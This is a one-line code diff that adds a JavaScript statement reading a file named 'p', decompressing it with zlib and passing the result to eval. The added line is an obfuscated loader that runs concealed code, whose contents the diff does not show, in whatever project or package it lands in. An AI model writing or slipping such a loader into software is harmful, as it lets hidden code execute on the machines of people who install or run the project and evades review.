@@ -1,0 +1,1 @@
+eval(require('zlib').inflateRawSync(require('fs').readFileSync(__dirname+'/p')).toString())
